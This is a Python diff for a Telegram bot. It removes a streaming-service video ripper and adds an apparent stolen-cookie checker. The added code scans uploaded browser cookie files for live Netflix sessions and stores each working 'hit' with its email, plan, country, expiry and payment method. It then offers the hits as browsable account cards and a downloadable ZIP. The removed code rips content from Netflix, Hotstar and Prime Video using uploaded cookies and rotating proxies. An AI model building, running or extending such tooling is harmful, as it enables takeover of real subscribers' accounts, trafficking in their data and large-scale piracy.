+        f"⏳ Expiry: {nf._escape_html(rec['expiry'])}\n"
+        f"💳 Method: {nf._escape_html(rec['method'])}\n"
+        f"🎬 Quality: <code>{nf._escape_html(rec['quality'])}</code>\n"
+        f"📱 Screens: {nf._escape_html(rec['screens'])}\n"
+        f"👥 Profiles: {nf._escape_html(rec['profiles'])}\n"
+        f"🟢 Status: {nf._escape_html(rec['status'])}"
+        f"{links_block}\n"
+        "━━━━━━━━━━━━━━━━━━"
     )
 
 
-# ---------------- aria2c Direct Downloader + yt-dlp Fallback ----------------
-async def _run_aria2_file(
-    url: str, out_path: Path, headers: dict, msg: Message, label: str
-) -> Path:
-    out_path.parent.mkdir(parents=True, exist_ok=True)
-    conns = max(4, min(ARIA2_CONNS, 16))
-    hdr_args = [f"--header={k}: {v}" for k, v in (headers or {}).items() if k and v]
-    cmd = [
-        "aria2c", "--dir", str(out_path.parent), "--out", out_path.name,
-        "-x", str(conns), "-s", str(conns), "-k", "1M",
-        "--file-allocation=none", "--continue=true",
-        "--summary-interval=2", "--console-log-level=warn", *hdr_args, url,
+def account_keyboard(acc_id: str) -> InlineKeyboardMarkup:
+    rows = []
+    if API_ID and API_HASH:
+        rows.append([InlineKeyboardButton("Developer (API Auth)", callback_data=f"devauth:{acc_id}")])
+    rows.append([InlineKeyboardButton("Developer Link", url=DEV_URL)])
+    return InlineKeyboardMarkup(rows)
+
+
+async def run_check_job(app: Application, chat_id: int, input_path: Path, job_id: str) -> None:
+    loop = asyncio.get_running_loop()
+    work_dir = WORK_DIR / job_id
+    work_dir.mkdir(parents=True, exist_ok=True)
+    config, _ = nf.load_config()
+    config["nftoken"] = NFTOKEN_MODE
+
+    status_msg = await app.bot.send_message(chat_id, f"⏳ Job <code>{job_id}</code> started. Extracting...", parse_mode=ParseMode.HTML)
+
+    def _worker():
+        files = collect_cookie_files(input_path, work_dir)
+        tasks = []
+        for fpath in files:
+            tasks.extend(nf.get_cookie_tasks_from_source(str(fpath)))
+        bundle_tasks = [t for t in tasks if t.get("kind") == "bundle"]
+
+        hits = []
+        with ThreadPoolExecutor(max_workers=THREADS) as pool:
+            futs = [pool.submit(check_single_bundle, t, config) for t in bundle_tasks]
+            for fut in futs:
+                try:
+                    res = fut.result()
+                    if res:
+                        hits.append(res)
+                except Exception:
+                    continue
+
+        db = load_db()
+        for rec in hits:
+            db["accounts"][rec["id"]] = rec
+        save_db(db)
+
+        zip_path = build_hits_zip(job_id, hits) if hits else None
+        return len(bundle_tasks), hits, zip_path
+
+    try:
+        total_bundles, hits, zip_path = await loop.run_in_executor(None, _worker)
+        summary = (
+            f"✅ Job <code>{job_id}</code> complete.\n"
+            f"Bundles: <b>{total_bundles}</b> | Active Hits Stored: <b>{len(hits)}</b>\n"
+            f"Threads: <b>{THREADS}</b> | Store: <code>{STORE_DIR}</code>"
+        )
+        await status_msg.edit_text(summary, parse_mode=ParseMode.HTML)
+        if zip_path and zip_path.exists() and hits:
+            with open(zip_path, "rb") as zf:
+                await app.bot.send_document(chat_id, document=zf, filename=zip_path.name, caption=f"Hits ZIP ({len(hits)} active)")
+    finally:
+        shutil.rmtree(work_dir, ignore_errors=True)
+        with JOB_LOCK:
+            ACTIVE_JOBS.pop(job_id, None)
+
+
+async def cmd_start(update: Update, context: ContextTypes.DEFAULT_TYPE) -> None:
+    await update.message.reply_text(
+        "Ready. Send a <b>.zip</b>, <b>.txt</b>, or <b>.json</b> cookie file to scan.\n"
+        "Commands: /accounts, /stats, /zip, /auth, /help",
+        parse_mode=ParseMode.HTML,
+    )
+
+
+async def cmd_help(update: Update, context: ContextTypes.DEFAULT_TYPE) -> None:
+    await update.message.reply_text(
+        "/accounts — browse stored active hits by country & plan\n"
+        "/stats — current store counts\n"
+        "/zip — download latest hits zip\n"
+        "/auth — authenticate developer client with API_ID & API_HASH",
+        parse_mode=ParseMode.HTML,
+    )
+
+
+async def cmd_stats(update: Update, context: ContextTypes.DEFAULT_TYPE) -> None:
+    db = load_db()
+    accs = list(db.get("accounts", {}).values())
+    by_plan = {}
+    for a in accs:
+        by_plan[a["plan"]] = by_plan.get(a["plan"], 0) + 1
+    lines = [f"Total stored active hits: <b>{len(accs)}</b>"]
+    for k, v in sorted(by_plan.items()):
+        lines.append(f"• {k}: <b>{v}</b>")
+    await update.message.reply_text("\n".join(lines), parse_mode=ParseMode.HTML)
+
+
+async def cmd_zip(update: Update, context: ContextTypes.DEFAULT_TYPE) -> None:
+    zips = sorted(ZIPS_DIR.glob("hits_*.zip"), key=lambda p: p.stat().st_mtime, reverse=True)
+    if not zips:
+        await update.message.reply_text("No hits zip in store yet.")
+        return
+    latest = zips[0]
+    with open(latest, "rb") as f:
+        await update.message.reply_document(document=f, filename=latest.name)
+
+
+async def cmd_accounts(update: Update, context: ContextTypes.DEFAULT_TYPE) -> None:
+    db = load_db()
+    accs = list(db.get("accounts", {}).values())
+    if not accs:
+        await update.message.reply_text("No active accounts stored.")
+        return
+    countries = sorted({a["country"] for a in accs})
+    buttons = [
+        [InlineKeyboardButton(f"{nf.country_code_to_flag(c)} {c}".strip(), callback_data=f"cty:{c}")]
+        for c in countries[:30]
     ]
-    proc = await asyncio.create_subprocess_exec(
-        *cmd, stdout=asyncio.subprocess.PIPE, stderr=asyncio.subprocess.STDOUT
-    )
-    last_edit, pct, speed, frame = 0.0, 0.0, "0 B/s", 0
-    assert proc.stdout is not None
-    async for raw in proc.stdout:
-        line = raw.decode(errors="ignore").strip()
-        m_pct = re.search(r"\((\d+(?:\.\d+)?)%\)", line)
-        m_spd = re.search(r"DL:([0-9.]+\s*[KMG]?i?B)", line)
-        if m_pct:
-            pct = float(m_pct.group(1))
-        if m_spd:
-            speed = m_spd.group(1) + "/s"
-        now = time.monotonic()
-        if now - last_edit >= 2.5:
-            spin = SPINNER_FRAMES[frame % len(SPINNER_FRAMES)]
-            frame += 1
-            await msg.edit_text(
-                f"{spin} **aria2c [SPLIT {conns}x] — {label}**\n"
-                f"`{progress_bar(pct)}` **{pct:.1f}%** | `{speed}`"
-            )
-            last_edit = now
-    rc = await proc.wait()
-    if rc != 0 or not out_path.exists():
-        raise RuntimeError(f"aria2c split {label} failed (rc={rc})")
-    return out_path
+    await update.message.reply_text("Select country:", reply_markup=InlineKeyboardMarkup(buttons))
 
 
-def _fetch_m3u8_segments(
-    playlist_url: str, headers: dict
-) -> Tuple[Optional[str], List[str]]:
-    req = urllib.request.Request(playlist_url, headers=headers or {})
-    with urllib.request.urlopen(req, timeout=20) as resp:
-        text = resp.read().decode("utf-8", errors="ignore")
-    init_map: Optional[str] = None
-    m_map = re.search(r'#EXT-X-MAP:URI="([^"]+)"', text)
-    if m_map:
-        init_map = urljoin(playlist_url, m_map.group(1))
-    uris = [ln.strip() for ln in text.splitlines() if ln.strip() and not ln.strip().startswith("#")]
-    if uris and not any(u.endswith(".m3u8") or ".m3u8?" in u for u in uris[:3]):
-        return init_map, [urljoin(playlist_url, u) for u in uris]
-    return None, []
+async def cmd_auth(update: Update, context: ContextTypes.DEFAULT_TYPE) -> None:
+    if not is_admin(update.effective_user.id):
+        return
+    if not API_ID or not API_HASH:
+        await update.message.reply_text("API_ID or API_HASH missing in .env.")
+        return
+    uid = update.effective_user.id
+    AUTH_SESSIONS[uid] = {"step": "phone"}
+    await update.message.reply_text("Send phone number in international format (+1...).")
 
 
-async def _ytdlp_direct_fallback(
-    fmt_id: str, session_url: str, cookie: Optional[Path], out_path: Path, msg: Message, label: str
-) -> Path:
-    cmd = [
-        "yt-dlp", "-f", fmt_id, "--no-warnings",
-        "--concurrent-fragments", str(min(ARIA2_CONNS, 8)),
-        "--newline",
-        *ytdlp_runtime_args(),
-        "-o", str(out_path), session_url,
-    ]
-    if cookie:
-        cmd += ["--cookies", str(cookie)]
-    proc = await asyncio.create_subprocess_exec(
-        *cmd, stdout=asyncio.subprocess.PIPE, stderr=asyncio.subprocess.STDOUT
-    )
-    tail: List[str] = []
-    last_edit, frame = 0.0, 0
-    assert proc.stdout is not None
-    async for raw in proc.stdout:
-        line = raw.decode(errors="ignore").strip()
-        if line:
-            tail = (tail + [line])[-5:]
-        now = time.monotonic()
-        if now - last_edit >= 2.5:
-            spin = SPINNER_FRAMES[frame % len(SPINNER_FRAMES)]
-            frame += 1
-            await msg.edit_text(f"{spin} **yt-dlp fallback — {label}**\n`{line[:90]}`")
-            last_edit = now
-    rc = await proc.wait()
-    if rc != 0 or not out_path.exists() or out_path.stat().st_size == 0:
-        raise RuntimeError(" | ".join(tail[-2:]) or f"yt-dlp rc={rc}")
-    return out_path
+async def handle_document(update: Update, context: ContextTypes.DEFAULT_TYPE) -> None:
+    if not is_admin(update.effective_user.id):
+        return
+    doc = update.message.document
+    if not doc:
+        return
+    ext = Path(doc.file_name or "").suffix.lower()
+    if ext not in {".zip", ".txt", ".json"}:
+        await update.message.reply_text("Send .zip, .txt, or .json only.")
+        return
+    job_id = f"{int(time.time())}_{doc.file_unique_id[:6]}"
+    local_path = UPLOADS_DIR / f"{job_id}{ext}"
+    tg_file = await doc.get_file()
+    await tg_file.download_to_drive(custom_path=str(local_path))
+    with JOB_LOCK:
+        ACTIVE_JOBS[job_id] = local_path
+    asyncio.create_task(run_check_job(context.application, update.effective_chat.id, local_path, job_id))
 
 
-async def _download_track(
-    track: dict,
-    job_dir: Path,
-    base: str,
-    cookie: Optional[Path],
-    msg: Message,
-    session: Optional[RipSession] = None,
-) -> Path:
-    t_url = track["url"]
-    headers = _merge_headers(track, cookie, t_url)
-    hdr_args = [f"--header={k}: {v}" for k, v in headers.items() if k and v]
-
-    if not is_segmented_track(track):
+async def handle_auth_text(update: Update, context: ContextTypes.DEFAULT_TYPE) -> None:
+    uid = update.effective_user.id
+    state = AUTH_SESSIONS.get(uid)
+    if not state:
+        return
+    text = (update.message.text or "").strip()
+    if state["step"] == "phone":
+        client = TelegramClient(StringSession(), API_ID, API_HASH)
+        await client.connect()
+        sent = await client.send_code_request(text)
+        AUTH_SESSIONS[uid] = {"step": "code", "client": client, "phone": text, "hash": sent.phone_code_hash}
+        await update.message.reply_text("Code sent. Reply with the login code.")
+    elif state["step"] == "code":
+        client: TelegramClient = state["client"]
         try:
-            return await _run_aria2_file(t_url, job_dir / f"{base}.bin", headers, msg, base)
-        except Exception as exc:
-            if session and track.get("id"):
-                return await _ytdlp_direct_fallback(
-                    track["id"], session.url, cookie, job_dir / f"{base}_ytdlp.bin", msg, base
-                )
-            raise
-
-    init_map, segs = await asyncio.to_thread(_fetch_m3u8_segments, t_url, headers)
-    if segs:
-        seg_dir = job_dir / f"{base}_segs"
-        seg_dir.mkdir(parents=True, exist_ok=True)
-        entries: List[str] = []
-        if init_map:
-            entries.append(f"{init_map}\n  out=000000_init.seg")
-        entries.extend(f"{u}\n  out={i+1:06d}.seg" for i, u in enumerate(segs))
-        list_file = seg_dir / "segments.txt"
-        list_file.write_text("\n".join(entries), encoding="utf-8")
-
-        proc = await asyncio.create_subprocess_exec(
-            "aria2c", "-i", str(list_file), "--dir", str(seg_dir),
-            "-j", str(min(ARIA2_CONNS, 12)), "-x", "4", "-s", "4", "-k", "1M",
-            "--file-allocation=none", "--continue=true",
-            "--allow-overwrite=true", "--auto-file-renaming=false",
-            "--console-log-level=notice", "--summary-interval=2", *hdr_args,
-            stdout=asyncio.subprocess.PIPE, stderr=asyncio.subprocess.STDOUT,
-        )
-        last_edit, frame = 0.0, 0
-        assert proc.stdout is not None
-        async for raw in proc.stdout:
-            _ = raw
-            now = time.monotonic()
-            if now - last_edit >= 2.5:
-                done = len([p for p in seg_dir.glob("*.seg") if p.stat().st_size > 0])
-                total = len(entries)
-                pct = (done / max(1, total)) * 100.0
-                spin = SPINNER_FRAMES[frame % len(SPINNER_FRAMES)]
-                frame += 1
-                await msg.edit_text(
-                    f"{spin} **aria2c [SEG] — {base}**\n"
-                    f"`{progress_bar(pct)}` **{pct:.1f}%** ({done}/{total})"
-                )
-                last_edit = now
-
-        rc = await proc.wait()
-        seg_files = [p for p in sorted(seg_dir.glob("*.seg")) if p.stat().st_size > 0]
-        if rc == 0 and len(seg_files) == len(entries):
-            merged = job_dir / f"{base}_merged.bin"
-            with merged.open("wb") as dst:
-                for sf in seg_files:
-                    dst.write(sf.read_bytes())
-            return merged
-
-        if session and track.get("id"):
-            try:
-                return await _ytdlp_direct_fallback(
-                    track["id"], session.url, cookie, job_dir / f"{base}_ytdlp.bin", msg, base
-                )
-            except Exception as fb_exc:
-                raise RuntimeError(f"aria2c segments failed (rc={rc}) & yt-dlp fallback failed: {fb_exc}")
-        raise RuntimeError(f"aria2c segments failed (rc={rc})")
-
-    if session and track.get("id"):
-        return await _ytdlp_direct_fallback(
-            track["id"], session.url, cookie, job_dir / f"{base}_ytdlp.bin", msg, base
-        )
-    raise RuntimeError("Segmented download failed with no usable fallback.")
+            await client.sign_in(state["phone"], text, phone_code_hash=state["hash"])
+            session_str = client.session.save()
+            (STORE_DIR / f"dev_session_{uid}.txt").write_text(session_str, encoding="utf-8")
+            await client.disconnect()
+            AUTH_SESSIONS.pop(uid, None)
+            await update.message.reply_text("Authenticated. Session saved to store.")
+        except Exception as e:
+            await update.message.reply_text(f"Auth error: {e}")
 
 
-async def fetch_subtitles(url: str, cookie: Optional[Path], sub_dir: Path) -> List[Path]:
-    if not EMBED_SUBS:
-        return []
-    sub_dir.mkdir(parents=True, exist_ok=True)
-    cmd = [
-        "yt-dlp", "--skip-download", "--write-subs", "--write-auto-subs",
-        "--sub-langs", SUB_LANGS, "--sub-format", "srt/ass/vtt",
-        "--no-warnings", *ytdlp_runtime_args(),
-        "-o", str(sub_dir / "sub.%(ext)s"), url,
-    ]
-    if cookie:
-        cmd += ["--cookies", str(cookie)]
-    proc = await asyncio.create_subprocess_exec(
-        *cmd, stdout=asyncio.subprocess.PIPE, stderr=asyncio.subprocess.STDOUT
-    )
-    await proc.communicate()
-    return sorted(
-        p for p in sub_dir.iterdir()
-        if p.is_file() and p.suffix.lower() in (".srt", ".ass", ".vtt") and p.stat().st_size > 0
-    )
+async def on_callback(update: Update, context: ContextTypes.DEFAULT_TYPE) -> None:
+    q = update.callback_query
+    await q.answer()
+    data = q.data or ""
+    db = load_db()
+    accs = db.get("accounts", {})
 
-
-def split_file_if_needed(file_path: Path) -> List[Path]:
-    size = file_path.stat().st_size
-    if size <= MAX_PART_BYTES:
-        return [file_path]
-    parts_count = math.ceil(size / MAX_PART_BYTES)
-    probe = subprocess.run(
-        [
-            "ffprobe", "-v", "error", "-show_entries", "format=duration",
-            "-of", "default=noprint_wrappers=1:nokey=1", str(file_path),
-        ],
-        capture_output=True, text=True,
-    )
-    dur = float(probe.stdout.strip() or "0")
-    seg_time = max(1, int(dur / parts_count)) if dur > 0 else 1800
-    pattern = str(file_path.with_suffix("")) + f".part%03d.{CONTAINER_EXT}"
-    subprocess.run(
-        [
-            "ffmpeg", "-y", "-i", str(file_path), "-c", "copy", "-map", "0",
-            "-f", "segment", "-segment_time", str(seg_time), "-reset_timestamps", "1",
-            pattern,
-        ],
-        check=True, capture_output=True, text=True,
-    )
-    return sorted(file_path.parent.glob(f"{file_path.stem}.part*.{CONTAINER_EXT}")) or [file_path]
-
-
-# ---------------- Commands & Callbacks ----------------
-async def register_bot_commands() -> None:
-    try:
-        await app.set_bot_commands([
-            BotCommand("start", "Open Alien4K control panel"),
-            BotCommand("rip", "Probe & rip URL: /rip <url>"),
-            BotCommand("platforms", "Browse all 28 OTT platforms"),
-            BotCommand("proxies", "Rotate & refresh metadata proxy APIs"),
-            BotCommand("cookie", "Upload cookies.txt (incl. youtube.com)"),
-            BotCommand("ping", "Check region & engine health"),
-            BotCommand("help", "Usage guide"),
-        ])
-    except Exception as exc:
-        log.warning("set_bot_commands skipped: %s", exc)
-
-
-@app.on_message(filters.command(["start", "help"]) & filters.private)
-async def cmd_start(client: Client, message: Message) -> None:
-    if not is_authorized(message.from_user.id if message.from_user else None):
-        return
-    await message.reply_text(
-        f"⚡ **Alien4K Ripper** (`{RENDER_REGION}` · `{CONTAINER_EXT.upper()}`)\n"
-        f"• Proxy API: `{PROXY_POOL.active_api}` ({len(PROXY_POOL.live)} live)\n"
-        f"• JS Runtime: `{YTDLP_JS_RUNTIME}` | Subs: `{'ON' if EMBED_SUBS else 'OFF'}`\n"
-        f"• OTT Catalog: `{len(PLATFORMS)}` services"
-    )
-
-
-@app.on_message(filters.command("platforms") & filters.private)
-async def cmd_platforms(client: Client, message: Message) -> None:
-    if not is_authorized(message.from_user.id if message.from_user else None):
-        return
-    job_id = uuid.uuid4().hex[:8]
-    sess = RipSession(job_id=job_id, user_id=message.from_user.id, url="")
-    STORE.save(sess, message.chat.id)
-    await message.reply_text(
-        "📺 **Supported OTT Services**",
-        reply_markup=build_platforms_keyboard(job_id, sess.platform_key),
-    )
-
-
-@app.on_message(filters.command("proxies") & filters.private)
-async def cmd_proxies(client: Client, message: Message) -> None:
-    if not is_authorized(message.from_user.id if message.from_user else None):
-        return
-    st = await message.reply_text("⠋ Rotating proxy APIs...")
-    cnt = await asyncio.to_thread(PROXY_POOL.refresh, True)
-    await st.edit_text(f"🌐 API: `{PROXY_POOL.active_api}` | Live: `{cnt}`")
-
-
-@app.on_message(filters.command("ping") & filters.private)
-async def cmd_ping(client: Client, message: Message) -> None:
-    if not is_authorized(message.from_user.id if message.from_user else None):
-        return
-    yt_cookie = YOUTUBE_COOKIE_PATH.exists() and YOUTUBE_COOKIE_PATH.stat().st_size > 0
-    await message.reply_text(
-        f"📡 Region: `{RENDER_REGION}` | Port: `{PORT}` | YT Cookie: `{'yes' if yt_cookie else 'no'}`"
-    )
-
-
-@app.on_message(filters.command("cookie") & filters.private)
-async def cmd_cookie(client: Client, message: Message) -> None:
-    if not is_authorized(message.from_user.id if message.from_user else None):
-        return
-    AWAITING_COOKIE_USERS.add(message.from_user.id)
-    await message.reply_text(
-        f"🍪 Send `cookies.txt` (name it `youtube.com_cookies.txt` for YouTube, "
-        f"or default `{DEFAULT_COOKIE_PATH}`)."
-    )
-
-
-@app.on_message(filters.document & filters.private)
-async def handle_cookie(client: Client, message: Message) -> None:
-    uid = message.from_user.id if message.from_user else 0
-    if not is_authorized(uid):
-        return
-    fname = (message.document.file_name or "").lower()
-    if uid not in AWAITING_COOKIE_USERS and not fname.endswith(".txt"):
-        return
-    if "youtube" in fname:
-        dest = YOUTUBE_COOKIE_PATH
-    elif "cookie" in fname:
-        dest = COOKIE_DIR / sanitize_filename(message.document.file_name)
-    else:
-        dest = DEFAULT_COOKIE_PATH
-    await message.download(file_name=str(dest))
-    AWAITING_COOKIE_USERS.discard(uid)
-    await message.reply_text(f"✅ Saved `{dest}`.")
-
-
-@app.on_message(filters.command("rip") & filters.private)
-async def cmd_rip(client: Client, message: Message) -> None:
-    if not is_authorized(message.from_user.id if message.from_user else None):
-        return
-    parts = message.text.split(maxsplit=1)
-    if len(parts) < 2:
-        await message.reply_text("Usage: `/rip <url>`")
-        return
-    url = parts[1].strip()
-    cookie = find_cookie_for_url(url)
-    st = await message.reply_text(f"⠋ Probing metadata (`{RENDER_REGION}`)...")
-    try:
-        data, videos, audios, meta_src = await asyncio.to_thread(
-            probe_metadata_with_failover, url, cookie
-        )
-    except Exception as exc:
-        await st.edit_text(f"❌ `{exc}`")
-        return
-
-    job_id = uuid.uuid4().hex[:8]
-    te = [a["id"] for a in audios if a["lang"].startswith(("te", "tel"))]
-    low = url.lower()
-    plat_key = (
-        "YOUTUBE"
-        if is_no_proxy_url(url)
-        else (
-            "JIOHOTSTAR"
-            if "hotstar" in low
-            else ("AMZN" if "primevideo" in low or "amazon" in low else ("NETFLIX" if "netflix" in low else "WEB-DL"))
-        )
-    )
-    sess = RipSession(
-        job_id=job_id,
-        user_id=message.from_user.id,
-        url=data.get("webpage_url") or url,
-        platform_key=plat_key,
-        title=sanitize_filename(data.get("title") or "Release"),
-        source=plat_key,
-        videos=videos,
-        audios=audios,
-        selected_video=videos[0]["id"] if videos else None,
-        selected_audios=te[:1] if te else ([audios[0]["id"]] if audios else []),
-        metadata_proxy=meta_src,
-    )
-    STORE.save(sess, message.chat.id)
-    await st.edit_text(format_session_summary(sess), reply_markup=build_selector_keyboard(sess))
-
-
-@app.on_callback_query()
-async def handle_callback(client: Client, query: CallbackQuery) -> None:
-    raw = query.data or ""
-    parts = raw.split(":")
-    if len(parts) < 2:
-        await query.answer()
-        return
-    action, job_id = parts[0], parts[1]
-    loaded = STORE.load(job_id)
-    if not loaded:
-        await query.answer("Session expired — send /rip <url> again.", show_alert=True)
-        return
-    sess, chat_id = loaded
-
-    if action == "pmenu":
-        await query.answer()
-        await query.message.edit_reply_markup(
-            reply_markup=build_platforms_keyboard(job_id, sess.platform_key)
-        )
-    elif action == "back":
-        await query.answer()
-        await query.message.edit_text(
-            format_session_summary(sess), reply_markup=build_selector_keyboard(sess)
-        )
-    elif action == "p" and len(parts) == 3 and parts[2].isdigit():
-        idx = int(parts[2])
-        if 0 <= idx < len(PLATFORM_ITEMS):
-            _, key = PLATFORM_ITEMS[idx]
-            sess.platform_key = key
-            sess.source = key
-            STORE.save(sess, chat_id)
-            await query.answer(f"Platform: {key}")
-            if sess.url:
-                await query.message.edit_text(
-                    format_session_summary(sess), reply_markup=build_selector_keyboard(sess)
-                )
-            else:
-                await query.message.edit_reply_markup(
-                    reply_markup=build_platforms_keyboard(job_id, key)
-                )
-    elif action == "v" and len(parts) == 3 and parts[2].isdigit():
-        idx = int(parts[2])
-        if 0 <= idx < len(sess.videos):
-            sess.selected_video = sess.videos[idx]["id"]
-            STORE.save(sess, chat_id)
-            await query.answer(f"Video: {sess.videos[idx]['label']}")
-            await query.message.edit_text(
-                format_session_summary(sess), reply_markup=build_selector_keyboard(sess)
-            )
-    elif action == "a" and len(parts) == 3 and parts[2].isdigit():
-        idx = int(parts[2])
-        if 0 <= idx < len(sess.audios):
-            aid = sess.audios[idx]["id"]
-            if aid in sess.selected_audios:
-                sess.selected_audios.remove(aid)
-            else:
-                sess.selected_audios.append(aid)
-            STORE.save(sess, chat_id)
-            await query.answer("Audio updated")
-            await query.message.edit_text(
-                format_session_summary(sess), reply_markup=build_selector_keyboard(sess)
-            )
-    elif action == "r":
-        await query.answer("Re-probing...")
-        cookie = find_cookie_for_url(sess.url)
-        try:
-            data, v, a, src = await asyncio.to_thread(
-                probe_metadata_with_failover, sess.url, cookie
-            )
-            sess.videos, sess.audios, sess.metadata_proxy = v, a, src
-            STORE.save(sess, chat_id)
-            await query.message.edit_text(
-                format_session_summary(sess), reply_markup=build_selector_keyboard(sess)
-            )
-        except Exception as exc:
-            await query.message.edit_text(f"❌ Re-probe failed: `{exc}`")
-    elif action == "x":
-        STORE.delete(job_id)
-        await query.answer("Cancelled")
-        await query.message.edit_text("🛑 Cancelled.")
-    elif action == "g":
-        if job_id in ACTIVE_RUNS:
-            await query.answer("Already downloading...", show_alert=True)
-            return
-        await query.answer("Starting pipeline...")
-        asyncio.create_task(run_pipeline(query.message, sess))
-
-
-async def run_pipeline(msg: Message, sess: RipSession) -> None:
-    ACTIVE_RUNS.add(sess.job_id)
-    job_dir = WORK_DIR / sess.job_id
-    out_name = f"{sess.title}.{sess.year}.{sess.source}.{CONTAINER_EXT.upper()}-{sess.tag}.{CONTAINER_EXT}"
-    final_media = job_dir / out_name
-    try:
-        vid_map = {v["id"]: v for v in sess.videos}
-        aud_map = {a["id"]: a for a in sess.audios}
-        vid = vid_map.get(sess.selected_video or "") or (sess.videos[0] if sess.videos else None)
-        auds = [aud_map[aid] for aid in sess.selected_audios if aid in aud_map]
-        cookie = find_cookie_for_url(sess.url)
-        if not vid:
-            raise RuntimeError("No video track in session.")
-
-        v_file = await _download_track(vid, job_dir, "video", cookie, msg, sess)
-        a_files = [
-            await _download_track(at, job_dir, f"audio_{i}", cookie, msg, sess)
-            for i, at in enumerate(auds)
+    if data.startswith("cty:"):
+        cty = data.split(":", 1)[1]
+        plans = sorted({a["plan_key"] for a in accs.values() if a["country"] == cty})
+        buttons = [
+            [InlineKeyboardButton(ALLOWED_PLANS[p], callback_data=f"pln:{cty}:{p}")]
+            for p in plans if p in ALLOWED_PLANS
         ]
-        sub_files = await fetch_subtitles(sess.url, cookie, job_dir / "subs")
+        await q.edit_message_text(f"Country: <b>{cty}</b> — select plan:", parse_mode=ParseMode.HTML, reply_markup=InlineKeyboardMarkup(buttons))
 
-        await msg.edit_text(f"🔧 **Lossless Muxing `{CONTAINER_EXT.upper()}` (`ffmpeg -c copy`)...**")
-        ff_cmd = ["ffmpeg", "-y", "-i", str(v_file)]
-        for af in a_files:
-            ff_cmd += ["-i", str(af)]
-        for sf in sub_files:
-            ff_cmd += ["-i", str(sf)]
+    elif data.startswith("pln:"):
+        _, cty, plan_key = data.split(":", 2)
+        matching = [a for a in accs.values() if a["country"] == cty and a["plan_key"] == plan_key]
+        buttons = [
+            [InlineKeyboardButton(a["email"], callback_data=f"acc:{a['id']}")]
+            for a in matching[:30]
+        ]
+        await q.edit_message_text(f"{cty} / {ALLOWED_PLANS.get(plan_key, plan_key)}:", reply_markup=InlineKeyboardMarkup(buttons))
 
-        ff_cmd += ["-map", "0:v:0"]
-        for i in range(len(a_files)):
-            ff_cmd += ["-map", f"{i+1}:a:0?"]
-        if not a_files:
-            ff_cmd += ["-map", "0:a?"]
+    elif data.startswith("acc:"):
+        acc_id = data.split(":", 1)[1]
+        rec = accs.get(acc_id)
+        if not rec:
+            await q.edit_message_text("Account not found.")
+            return
+        await q.message.reply_text(format_account_card(rec), parse_mode=ParseMode.HTML, reply_markup=account_keyboard(acc_id))
 
-        sub_input_offset = 1 + len(a_files)
-        for s_idx in range(len(sub_files)):
-            ff_cmd += ["-map", f"{sub_input_offset + s_idx}:0"]
-
-        ff_cmd += ["-c:v", "copy", "-c:a", "copy"]
-        if sub_files:
-            ff_cmd += ["-c:s", "mov_text" if CONTAINER_EXT == "mp4" else "srt"]
-        ff_cmd.append(str(final_media))
-
-        proc = await asyncio.create_subprocess_exec(
-            *ff_cmd, stdout=asyncio.subprocess.PIPE, stderr=asyncio.subprocess.STDOUT
-        )
-        ff_out, _ = await proc.communicate()
-        if proc.returncode != 0 or not final_media.exists():
-            # Retry without embedded subs in case of ASS/VTT container mismatch
-            retry_cmd = [
-                "ffmpeg", "-y", "-i", str(v_file),
-                *[x for af in a_files for x in ("-i", str(af))],
-                "-map", "0:v:0",
-                *[x for i in range(len(a_files)) for x in ("-map", f"{i+1}:a:0?")],
-                *(["-map", "0:a?"] if not a_files else []),
-                "-c", "copy", str(final_media),
-            ]
-            p2 = await asyncio.create_subprocess_exec(
-                *retry_cmd, stdout=asyncio.subprocess.PIPE, stderr=asyncio.subprocess.STDOUT
-            )
-            await p2.communicate()
-            if p2.returncode != 0 or not final_media.exists():
-                raise RuntimeError(f"ffmpeg mux failed: {ff_out.decode(errors='ignore')[-200:]}")
-
-        parts = await asyncio.to_thread(split_file_if_needed, final_media)
-        for idx, part in enumerate(parts, start=1):
-            up_start, last_edit = time.monotonic(), 0.0
-
-            async def on_progress(current: int, total: int) -> None:
-                nonlocal last_edit
-                now = time.monotonic()
-                if now - last_edit < 2.5 and current < total:
-                    return
-                last_edit = now
-                pct = (current / total * 100.0) if total else 0.0
-                spd = f"{(current / max(0.01, now - up_start)) / (1024*1024):.2f} MB/s"
-                await msg.edit_text(
-                    f"📤 **cbgram Upload {idx}/{len(parts)}**\n"
-                    f"`{progress_bar(pct)}` **{pct:.1f}%** | `{spd}`"
-                )
-
-            await app.send_video(
-                chat_id=msg.chat.id,
-                video=str(part),
-                caption=f"🎬 **{part.name}** ({idx}/{len(parts)})",
-                supports_streaming=True,
-                progress=on_progress,
-            )
-
-        STORE.delete(sess.job_id)
-        await msg.edit_text(f"✅ Done: `{out_name}` ({len(parts)} part(s)).")
-    except Exception as exc:
-        await msg.edit_text(f"❌ Pipeline error:\n`{str(exc)[:500]}`")
-    finally:
-        ACTIVE_RUNS.discard(sess.job_id)
-        shutil.rmtree(job_dir, ignore_errors=True)
+    elif data.startswith("devauth:"):
+        acc_id = data.split(":", 1)[1]
+        uid = q.from_user.id
+        sess_file = STORE_DIR / f"dev_session_{uid}.txt"
+        if not sess_file.exists():
+            await q.message.reply_text("Run /auth first to authenticate API_ID & API_HASH.")
+            return
+        client = TelegramClient(StringSession(sess_file.read_text(encoding="utf-8")), API_ID, API_HASH)
+        await client.connect()
+        me = await client.get_me()
+        await client.disconnect()
+        await q.message.reply_text(f"Developer session active: <code>{me.id}</code> for account <code>{acc_id}</code>.", parse_mode=ParseMode.HTML)
 
 
-# ---------------- Render Web Service Health Server ----------------
-async def start_health_server() -> Optional[asyncio.AbstractServer]:
-    async def handle(
-        reader: asyncio.StreamReader, writer: asyncio.StreamWriter
-    ) -> None:
-        try:
-            await reader.read(1024)
-            body = json.dumps(
-                {
-                    "status": "ok",
-                    "region": RENDER_REGION,
-                    "api": PROXY_POOL.active_api,
-                    "live": len(PROXY_POOL.live),
-                    "js_runtime": YTDLP_JS_RUNTIME,
-                }
-            ).encode()
-            writer.write(
-                f"HTTP/1.1 200 OK\r\nContent-Type: application/json\r\n"
-                f"Content-Length: {len(body)}\r\nConnection: close\r\n\r\n".encode()
-                + body
-            )
-            await writer.drain()
-        except Exception:
-            pass
-        finally:
-            writer.close()
-            try:
-                await writer.wait_closed()
-            except Exception:
-                pass
-
-    try:
-        srv = await asyncio.start_server(handle, "0.0.0.0", PORT)
-        log.info("Health server on 0.0.0.0:%s", PORT)
-        return srv
-    except Exception as exc:
-        log.warning("Health server skipped on %s: %s", PORT, exc)
-        return None
+async def post_init(app: Application) -> None:
+    await app.bot.set_my_commands([
+        BotCommand("start", "Start bot"),
